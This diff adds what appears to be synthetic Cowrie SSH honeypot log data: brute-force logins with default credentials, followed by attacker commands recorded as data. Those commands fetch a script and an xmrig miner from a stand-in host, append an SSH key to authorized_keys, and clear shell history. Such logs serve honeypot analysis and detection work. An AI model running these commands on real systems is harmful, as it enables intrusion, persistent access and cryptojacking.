@@ -1,0 +1,115 @@
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.5", "session": "s0001", "timestamp": "2026-12-01T00:05:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "root", "password": "123456", "timestamp": "2026-12-01T00:05:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "test", "password": "123456", "timestamp": "2026-12-01T00:05:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "ubuntu", "password": "toor", "timestamp": "2026-12-01T00:05:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "root", "password": "toor", "timestamp": "2026-12-01T00:05:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "admin", "password": "123456", "timestamp": "2026-12-01T00:05:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0001", "username": "root", "password": "root", "timestamp": "2026-12-01T00:05:25.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.5", "session": "s0001", "username": "root", "password": "123456", "timestamp": "2026-12-01T00:06:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.5", "session": "s0001", "input": "whoami", "timestamp": "2026-12-01T00:06:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.5", "session": "s0001", "input": "echo 'ssh-rsa AAAA...' >> ~/.ssh/authorized_keys", "timestamp": "2026-12-01T00:06:13.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.5", "session": "s0001", "input": "uname -a", "timestamp": "2026-12-01T00:06:16.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.5", "session": "s0002", "timestamp": "2026-12-01T00:32:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "root", "password": "admin", "timestamp": "2026-12-01T00:32:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "test", "password": "123456", "timestamp": "2026-12-01T00:32:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "test", "password": "toor", "timestamp": "2026-12-01T00:32:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "pi", "password": "123456", "timestamp": "2026-12-01T00:32:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "admin", "password": "123456", "timestamp": "2026-12-01T00:32:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "test", "password": "admin", "timestamp": "2026-12-01T00:32:25.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0002", "username": "ubuntu", "password": "root", "timestamp": "2026-12-01T00:32:30.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.5", "session": "s0002", "username": "root", "password": "123456", "timestamp": "2026-12-01T00:33:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.5", "session": "s0002", "input": "cd /tmp && wget http://198.51.100.200/x.sh -O x.sh && chmod +x x.sh", "timestamp": "2026-12-01T00:33:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.5", "session": "s0002", "input": "cat /proc/cpuinfo", "timestamp": "2026-12-01T00:33:13.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.5", "session": "s0003", "timestamp": "2026-12-01T00:36:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "test", "password": "raspberry", "timestamp": "2026-12-01T00:36:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "admin", "password": "password", "timestamp": "2026-12-01T00:36:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "root", "password": "toor", "timestamp": "2026-12-01T00:36:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "root", "password": "toor", "timestamp": "2026-12-01T00:36:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "root", "password": "toor", "timestamp": "2026-12-01T00:36:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "admin", "password": "root", "timestamp": "2026-12-01T00:36:25.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.5", "session": "s0003", "username": "test", "password": "root", "timestamp": "2026-12-01T00:36:30.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "198.51.100.23", "session": "s0004", "timestamp": "2026-12-01T00:55:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "ubuntu", "password": "password", "timestamp": "2026-12-01T00:55:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "admin", "password": "admin", "timestamp": "2026-12-01T00:55:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "admin", "password": "123456", "timestamp": "2026-12-01T00:55:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "test", "password": "password", "timestamp": "2026-12-01T00:55:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "test", "password": "root", "timestamp": "2026-12-01T00:55:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0004", "username": "ubuntu", "password": "raspberry", "timestamp": "2026-12-01T00:55:25.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "198.51.100.23", "session": "s0004", "username": "root", "password": "123456", "timestamp": "2026-12-01T00:56:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "198.51.100.23", "session": "s0004", "input": "whoami", "timestamp": "2026-12-01T00:56:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "198.51.100.23", "session": "s0004", "input": "echo 'ssh-rsa AAAA...' >> ~/.ssh/authorized_keys", "timestamp": "2026-12-01T00:56:13.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "198.51.100.23", "session": "s0005", "timestamp": "2026-12-01T01:01:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "ubuntu", "password": "admin", "timestamp": "2026-12-01T01:01:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "pi", "password": "root", "timestamp": "2026-12-01T01:01:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "root", "password": "raspberry", "timestamp": "2026-12-01T01:01:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "root", "password": "toor", "timestamp": "2026-12-01T01:01:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "test", "password": "password", "timestamp": "2026-12-01T01:01:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "ubuntu", "password": "raspberry", "timestamp": "2026-12-01T01:01:25.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "ubuntu", "password": "toor", "timestamp": "2026-12-01T01:01:30.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "pi", "password": "toor", "timestamp": "2026-12-01T01:01:35.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0005", "username": "pi", "password": "123456", "timestamp": "2026-12-01T01:01:40.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "198.51.100.23", "session": "s0006", "timestamp": "2026-12-01T01:10:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:10:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "ubuntu", "password": "raspberry", "timestamp": "2026-12-01T01:10:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "test", "password": "raspberry", "timestamp": "2026-12-01T01:10:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "pi", "password": "password", "timestamp": "2026-12-01T01:10:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "pi", "password": "raspberry", "timestamp": "2026-12-01T01:10:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "198.51.100.23", "session": "s0006", "username": "ubuntu", "password": "123456", "timestamp": "2026-12-01T01:10:25.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "192.0.2.77", "session": "s0007", "timestamp": "2026-12-01T01:16:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "root", "password": "root", "timestamp": "2026-12-01T01:16:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "root", "password": "admin", "timestamp": "2026-12-01T01:16:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "ubuntu", "password": "admin", "timestamp": "2026-12-01T01:16:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "admin", "password": "root", "timestamp": "2026-12-01T01:16:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "pi", "password": "root", "timestamp": "2026-12-01T01:16:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "root", "password": "admin", "timestamp": "2026-12-01T01:16:25.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0007", "username": "pi", "password": "root", "timestamp": "2026-12-01T01:16:30.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "192.0.2.77", "session": "s0007", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:17:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0007", "input": "echo 'ssh-rsa AAAA...' >> ~/.ssh/authorized_keys", "timestamp": "2026-12-01T01:17:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0007", "input": "cd /tmp && wget http://198.51.100.200/x.sh -O x.sh && chmod +x x.sh", "timestamp": "2026-12-01T01:17:13.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0007", "input": "curl -s http://198.51.100.200/xmrig -o /tmp/xmrig", "timestamp": "2026-12-01T01:17:16.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "192.0.2.77", "session": "s0008", "timestamp": "2026-12-01T01:30:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0008", "username": "pi", "password": "admin", "timestamp": "2026-12-01T01:30:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0008", "username": "admin", "password": "123456", "timestamp": "2026-12-01T01:30:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0008", "username": "admin", "password": "admin", "timestamp": "2026-12-01T01:30:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0008", "username": "admin", "password": "raspberry", "timestamp": "2026-12-01T01:30:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0008", "username": "admin", "password": "123456", "timestamp": "2026-12-01T01:30:20.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "192.0.2.77", "session": "s0008", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:31:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0008", "input": "cd /tmp && wget http://198.51.100.200/x.sh -O x.sh && chmod +x x.sh", "timestamp": "2026-12-01T01:31:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0008", "input": "history -c", "timestamp": "2026-12-01T01:31:13.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0008", "input": "uname -a", "timestamp": "2026-12-01T01:31:16.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "192.0.2.77", "session": "s0009", "timestamp": "2026-12-01T01:35:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "test", "password": "password", "timestamp": "2026-12-01T01:35:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "test", "password": "toor", "timestamp": "2026-12-01T01:35:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "ubuntu", "password": "admin", "timestamp": "2026-12-01T01:35:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "test", "password": "toor", "timestamp": "2026-12-01T01:35:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "root", "password": "root", "timestamp": "2026-12-01T01:35:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "192.0.2.77", "session": "s0009", "username": "test", "password": "root", "timestamp": "2026-12-01T01:35:25.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "192.0.2.77", "session": "s0009", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:36:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0009", "input": "whoami", "timestamp": "2026-12-01T01:36:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0009", "input": "crontab -l", "timestamp": "2026-12-01T01:36:13.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0009", "input": "curl -s http://198.51.100.200/xmrig -o /tmp/xmrig", "timestamp": "2026-12-01T01:36:16.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0009", "input": "free -m", "timestamp": "2026-12-01T01:36:19.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "192.0.2.77", "session": "s0009", "input": "uname -a", "timestamp": "2026-12-01T01:36:22.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.99", "session": "s0010", "timestamp": "2026-12-01T01:38:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0010", "username": "pi", "password": "admin", "timestamp": "2026-12-01T01:38:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0010", "username": "root", "password": "password", "timestamp": "2026-12-01T01:38:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0010", "username": "test", "password": "123456", "timestamp": "2026-12-01T01:38:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0010", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:38:15.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.99", "session": "s0010", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:39:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0010", "input": "curl -s http://198.51.100.200/xmrig -o /tmp/xmrig", "timestamp": "2026-12-01T01:39:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0010", "input": "uname -a", "timestamp": "2026-12-01T01:39:13.000000Z"}
+{"eventid": "cowrie.session.connect", "src_ip": "203.0.113.99", "session": "s0011", "timestamp": "2026-12-01T01:41:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "admin", "password": "toor", "timestamp": "2026-12-01T01:41:00.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "pi", "password": "admin", "timestamp": "2026-12-01T01:41:05.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "ubuntu", "password": "password", "timestamp": "2026-12-01T01:41:10.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "test", "password": "password", "timestamp": "2026-12-01T01:41:15.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "pi", "password": "123456", "timestamp": "2026-12-01T01:41:20.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "root", "password": "root", "timestamp": "2026-12-01T01:41:25.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "pi", "password": "root", "timestamp": "2026-12-01T01:41:30.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "pi", "password": "password", "timestamp": "2026-12-01T01:41:35.000000Z"}
+{"eventid": "cowrie.login.failed", "src_ip": "203.0.113.99", "session": "s0011", "username": "root", "password": "admin", "timestamp": "2026-12-01T01:41:40.000000Z"}
+{"eventid": "cowrie.login.success", "src_ip": "203.0.113.99", "session": "s0011", "username": "root", "password": "123456", "timestamp": "2026-12-01T01:42:00.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0011", "input": "cd /tmp && wget http://198.51.100.200/x.sh -O x.sh && chmod +x x.sh", "timestamp": "2026-12-01T01:42:10.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0011", "input": "crontab -l", "timestamp": "2026-12-01T01:42:13.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0011", "input": "echo 'ssh-rsa AAAA...' >> ~/.ssh/authorized_keys", "timestamp": "2026-12-01T01:42:16.000000Z"}
+{"eventid": "cowrie.command.input", "src_ip": "203.0.113.99", "session": "s0011", "input": "curl -s http://198.51.100.200/xmrig -o /tmp/xmrig", "timestamp": "2026-12-01T01:42:19.000000Z"}
